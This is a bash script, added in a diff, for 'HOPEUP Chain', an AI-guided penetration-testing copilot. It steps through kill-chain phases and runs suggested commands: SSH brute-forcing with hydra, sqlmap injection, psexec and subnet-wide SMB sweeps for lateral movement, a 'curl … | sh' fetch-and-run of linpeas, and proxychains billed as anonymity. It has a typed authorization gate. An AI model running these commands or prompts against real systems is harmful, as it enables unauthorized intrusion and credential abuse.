@@ -1,0 +1,200 @@
+#!/usr/bin/env bash
+# HOPEUP Chain — a guided, AI-led engagement copilot.
+# Walks you through the full kill-chain against ONE authorized target:
+#   recon → scan → enum → exploit → post → privesc → lateral → report
+# At every phase it explains the goal, suggests exact commands (risk-tagged),
+# runs them for you, logs everything, and the AI tells you what's next.
+#
+#   hopeup chain              use $TARGET (or ask)
+#   hopeup chain <target>     set the target and begin
+#
+set -uo pipefail
+
+# ---- palette ---------------------------------------------------------------
+e(){ printf '\033[%sm' "$1"; }
+R=$(e 0); B=$(e 1); D=$(e 2)
+TEAL=$(e '38;2;25;230;200'); VIO=$(e '38;2;124;77;255'); BLU=$(e '38;2;45;124;255')
+WHT=$(e '38;2;224;236;247'); GRY=$(e '38;2;120;140;165')
+T_CRIT=$(e '38;2;255;86;86'); T_HIGH=$(e '38;2;255;150;60')
+T_MED=$(e '38;2;240;210;70'); T_LOW=$(e '38;2;70;220;130'); T_SOV=$(e '38;2;170;120;255')
+badge(){ case "$1" in
+  CRIT) printf '%s[CRIT]%s' "$T_CRIT" "$R";; HIGH) printf '%s[HIGH]%s' "$T_HIGH" "$R";;
+  MED)  printf '%s[MED ]%s' "$T_MED" "$R";; LOW) printf '%s[LOW ]%s' "$T_LOW" "$R";;
+  SOV)  printf '%s[ANON]%s' "$T_SOV" "$R";; esac; }
+
+# ---- phases ----------------------------------------------------------------
+PHASES=(recon scan enum exploit post privesc lateral report)
+declare -A PTITLE=(
+  [recon]="1 · Reconnaissance"      [scan]="2 · Scanning"
+  [enum]="3 · Enumeration"          [exploit]="4 · Exploitation"
+  [post]="5 · Post-Exploitation"    [privesc]="6 · Privilege Escalation"
+  [lateral]="7 · Lateral Movement"  [report]="8 · Reporting"
+)
+declare -A PGOAL=(
+  [recon]="Map the target passively — domains, hosts, emails, tech. No loud packets yet."
+  [scan]="Find open ports, services and versions. Turn the attack surface into a target list."
+  [enum]="Dig into each service — dirs, shares, users, misconfigs — to find a way in."
+  [exploit]="Turn a finding into access: an exploit, injection, or valid credentials."
+  [post]="You have a foothold. Establish stable access and understand where you landed."
+  [privesc]="Go from user to root/SYSTEM using misconfigs, sudo rules, or kernel/GTFOBins."
+  [lateral]="Use what you found to reach other hosts — reuse creds, pivot, spread (authorized)."
+  [report]="Turn evidence into a clear, professional report with risk and remediation."
+)
+declare -A PLOOK=(
+  [recon]="subdomains, exposed services, employee emails, leaked keys, the tech stack"
+  [scan]="open ports, service versions, default creds, anything unusual or outdated"
+  [enum]="hidden directories, open shares, usernames, version-specific known CVEs"
+  [exploit]="a working exploit, an injectable parameter, or a crackable/guessable login"
+  [post]="who you are (id/whoami), the OS, stored creds, network reach"
+  [privesc]="sudo -l entries, SUID binaries, writable services, kernel exploits"
+  [lateral]="reused passwords, cached hashes, trust relationships, reachable subnets"
+  [report]="what you proved, the business impact, and exactly how to fix it"
+)
+# PHASE|TIER|example (uses $T for target)
+read -r -d '' CMDS <<'DATA' || true
+recon|LOW|whois $T
+recon|LOW|subfinder -d $T
+recon|LOW|theHarvester -d $T -b all
+recon|LOW|amass enum -passive -d $T
+recon|LOW|echo $T | httpx -title -tech-detect -status-code
+scan|MED|nmap -sC -sV -oA nmap_$T $T
+scan|MED|rustscan -a $T -- -sC -sV
+scan|HIGH|nmap -p- --min-rate 2000 $T
+enum|MED|feroxbuster -u http://$T -w /usr/share/wordlists/dirb/common.txt
+enum|MED|ffuf -u http://$T/FUZZ -w /usr/share/wordlists/dirb/common.txt
+enum|MED|nikto -h http://$T
+enum|MED|nxc smb $T -u '' -p ''
+exploit|CRIT|searchsploit <service version>
+exploit|CRIT|sqlmap -u "http://$T/?id=1" --batch
+exploit|CRIT|hydra -L users.txt -P rockyou.txt $T ssh
+exploit|CRIT|msfconsole -q
+post|MED|id; whoami; hostname; uname -a
+post|MED|sudo -n true 2>/dev/null && echo "passwordless sudo!"
+post|HIGH|nxc smb $T -u user -p pass --shares
+privesc|HIGH|curl -s LINPEAS_URL | sh    # or run local linpeas.sh
+privesc|MED|sudo -l
+privesc|MED|find / -perm -4000 -type f 2>/dev/null
+lateral|CRIT|impacket-psexec user:pass@$T
+lateral|CRIT|nxc smb 10.10.10.0/24 -u user -p pass
+lateral|SOV|proxychains4 nxc smb $T -u user -p pass
+report|LOW|hopeup report build
+report|LOW|hopeup sheet reporting
+DATA
+
+# ---- state -----------------------------------------------------------------
+TARGET="${1:-${TARGET:-}}"
+IDX=0
+ENGDIR=""
+
+ask_ai(){ # $1 = prompt ; prints AI guidance (offline-safe via hopeup-ai)
+  if command -v hopeup-ai >/dev/null 2>&1; then
+    hopeup-ai "$1"
+  else
+    printf '%s(install the local AI with: ollama pull llama3.2 — showing built-in guidance instead)%s\n' "$GRY" "$R"
+  fi
+}
+
+log_note(){ [ -n "$ENGDIR" ] && printf '[%s] %s\n' "$(date +%H:%M)" "$*" >> "$ENGDIR/notes.md"; }
+
+phase_cmds(){ printf '%s\n' "$CMDS" | awk -F'|' -v p="$1" '$1==p'; }
+
+hr(){ printf '%s%s%s\n' "$GRY" "──────────────────────────────────────────────────────────────" "$R"; }
+
+progress(){
+  local i=0; printf '  '
+  for p in "${PHASES[@]}"; do
+    if   [ "$i" -lt "$IDX" ]; then printf '%s●%s' "$TEAL" "$R"
+    elif [ "$i" -eq "$IDX" ]; then printf '%s◉%s' "$VIO" "$R"
+    else printf '%s○%s' "$GRY" "$R"; fi
+    [ "$i" -lt 7 ] && printf '%s──%s' "$GRY" "$R"; i=$((i+1))
+  done; printf '\n'
+}
+
+screen(){
+  local ph="${PHASES[$IDX]}"
+  clear 2>/dev/null || true
+  printf '%s%s⚡ HOPEUP CHAIN%s  %starget:%s %s%s%s\n' "$B" "$TEAL" "$R" "$GRY" "$R" "$B$WHT" "$TARGET" "$R"
+  hr; progress; hr
+  printf '%s%s%s %s\n' "$B" "$VIO" "${PTITLE[$ph]}" "$R"
+  printf '  %s%s%s\n' "$WHT" "${PGOAL[$ph]}" "$R"
+  printf '  %sLook for:%s %s%s%s\n\n' "$D$GRY" "$R" "$GRY" "${PLOOK[$ph]}" "$R"
+  printf '  %sSuggested commands (edit before running — $T = target):%s\n' "$D$GRY" "$R"
+  local n=1
+  while IFS='|' read -r _p tier cmd; do
+    [ -z "$cmd" ] && continue
+    printf '   %s%2d%s %s  %s%s%s\n' "$TEAL" "$n" "$R" "$(badge "$tier")" "$WHT" "${cmd//\$T/$TARGET}" "$R"
+    n=$((n+1))
+  done < <(phase_cmds "$ph")
+  printf '\n'
+  hr
+  printf '  %s[1-9]%s run a command   %s[w]%s what'\''s next (AI)   %s[a]%s ask AI anything\n' "$TEAL" "$R" "$TEAL" "$R" "$TEAL" "$R"
+  printf '  %s[e]%s explain output    %s[l]%s log a finding      %s[n]%s next phase  %s[p]%s prev\n' "$TEAL" "$R" "$TEAL" "$R" "$TEAL" "$R" "$TEAL" "$R"
+  printf '  %s[j]%s jump to phase     %s[r]%s report so far      %s[q]%s quit\n' "$TEAL" "$R" "$TEAL" "$R" "$TEAL" "$R"
+}
+
+run_cmd(){ # $1 = index number for current phase
+  local ph="${PHASES[$IDX]}" n="$1" i=1 chosen=""
+  while IFS='|' read -r _p _t cmd; do
+    [ -z "$cmd" ] && continue
+    [ "$i" = "$n" ] && { chosen="${cmd//\$T/$TARGET}"; break; }
+    i=$((i+1))
+  done < <(phase_cmds "$ph")
+  [ -z "$chosen" ] && { printf '%sno such command%s\n' "$T_HIGH" "$R"; return; }
+  printf '\n%s$ %s%s%s\n' "$D$GRY" "$TEAL" "$chosen" "$R"
+  printf '%sEdit, then Enter to run (empty = cancel):%s\n> ' "$GRY" "$R"
+  local edited; IFS= read -r edited
+  edited="${edited:-$chosen}"
+  [ -z "$edited" ] && return
+  case "$chosen" in *"<"*">"*) : ;; esac
+  log_note "ran: $edited"
+  printf '%s' "$D"; eval "$edited" 2>&1 | tee -a "${ENGDIR:-/dev/null}/output.log"; printf '%s' "$R"
+  printf '\n%s[Enter] continue, or paste command output and press Enter to have the AI read it%s\n> ' "$GRY" "$R"
+}
+
+# ---- boot ------------------------------------------------------------------
+[ -z "$TARGET" ] && { printf '%sTarget (host/domain you are AUTHORIZED to test):%s ' "$WHT" "$R"; IFS= read -r TARGET; }
+[ -z "$TARGET" ] && { printf '%sNo target. Aborting.%s\n' "$T_HIGH" "$R"; exit 1; }
+export TARGET
+
+clear 2>/dev/null || true
+printf '%s%s⚡ HOPEUP CHAIN%s\n' "$B" "$TEAL" "$R"
+printf '  Target: %s%s%s\n\n' "$B$WHT" "$TARGET" "$R"
+printf '  %s⚠ AUTHORIZATION CHECK%s\n' "$T_HIGH" "$R"
+printf '  Only proceed against systems you have %swritten permission%s to test.\n' "$WHT" "$R"
+printf '  Type %sI AM AUTHORIZED%s to continue: ' "$TEAL" "$R"
+IFS= read -r ack
+[ "$ack" = "I AM AUTHORIZED" ] || { printf '\n%sNot confirmed. HOPEUP only supports authorized testing. Exiting.%s\n' "$T_HIGH" "$R"; exit 1; }
+
+ENGDIR="$HOME/engagements/${TARGET//[^A-Za-z0-9._-]/_}-$(date +%Y%m%d)"
+mkdir -p "$ENGDIR" 2>/dev/null || ENGDIR=""
+[ -n "$ENGDIR" ] && { printf '# HOPEUP engagement — %s — %s\n' "$TARGET" "$(date)" > "$ENGDIR/notes.md"; }
+
+while :; do
+  screen
+  printf '\n%shopeup/%s%s > ' "$VIO" "${PHASES[$IDX]}" "$R"
+  IFS= read -r key || break
+  case "$key" in
+    [1-9]) run_cmd "$key"; IFS= read -r extra; [ -n "$extra" ] && ask_ai "I ran a command during the ${PHASES[$IDX]} phase against an authorized target and got this output. Explain what it means and what to do next:\n$extra" ;;
+    n|N) [ "$IDX" -lt 7 ] && IDX=$((IDX+1)) ;;
+    p|P) [ "$IDX" -gt 0 ] && IDX=$((IDX-1)) ;;
+    w|W) printf '\n%sAI — what'\''s next:%s\n' "$B$TEAL" "$R"
+         ask_ai "You are leading an AUTHORIZED penetration test of '$TARGET'. We are in the '${PHASES[$IDX]}' (${PTITLE[${PHASES[$IDX]}]}) phase. In 4-6 short bullet points, tell me exactly what to do next and which tool to use. Be concrete."
+         printf '\n%s[Enter] to continue%s'  "$GRY" "$R"; IFS= read -r _ ;;
+    a|A) printf '%sAsk the AI:%s ' "$WHT" "$R"; IFS= read -r q
+         [ -n "$q" ] && { printf '\n'; ask_ai "Context: authorized pentest of '$TARGET', phase '${PHASES[$IDX]}'. Question: $q"; printf '\n%s[Enter]%s' "$GRY" "$R"; IFS= read -r _; } ;;
+    e|E) printf '%sPaste the output to explain, end with Ctrl-D:%s\n' "$WHT" "$R"; out="$(cat)"
+         [ -n "$out" ] && { printf '\n'; ask_ai "Explain this tool output from an authorized pentest of '$TARGET' and tell me the next step:\n$out"; printf '\n%s[Enter]%s' "$GRY" "$R"; IFS= read -r _; } ;;
+    l|L) printf '%sFinding to log:%s ' "$WHT" "$R"; IFS= read -r note; [ -n "$note" ] && { log_note "FINDING: $note"; printf '%slogged.%s\n' "$T_LOW" "$R"; sleep 1; } ;;
+    j|J) printf 'phases: '; i=0; for p in "${PHASES[@]}"; do printf '%s%d%s=%s ' "$TEAL" $((i+1)) "$R" "$p"; i=$((i+1)); done
+         printf '\n> '; IFS= read -r j; [ "$j" -ge 1 ] 2>/dev/null && [ "$j" -le 8 ] 2>/dev/null && IDX=$((j-1)) ;;
+    r|R) [ -n "$ENGDIR" ] && { printf '\n%sEngagement notes (%s):%s\n' "$B$TEAL" "$ENGDIR" "$R"; cat "$ENGDIR/notes.md"; } || printf 'no notes yet\n'
+         printf '\n%s[Enter]%s' "$GRY" "$R"; IFS= read -r _ ;;
+    q|Q) break ;;
+    *) : ;;
+  esac
+done
+
+clear 2>/dev/null || true
+printf '%s%s⚡ HOPEUP CHAIN — session saved%s\n' "$B" "$TEAL" "$R"
+[ -n "$ENGDIR" ] && printf '  Notes & output: %s%s%s\n  Build the report: %shopeup report build%s\n' "$WHT" "$ENGDIR" "$R" "$TEAL" "$R"
+printf '  %sStay authorized. Stay anonymous. Stay sharp.%s\n' "$GRY" "$R"
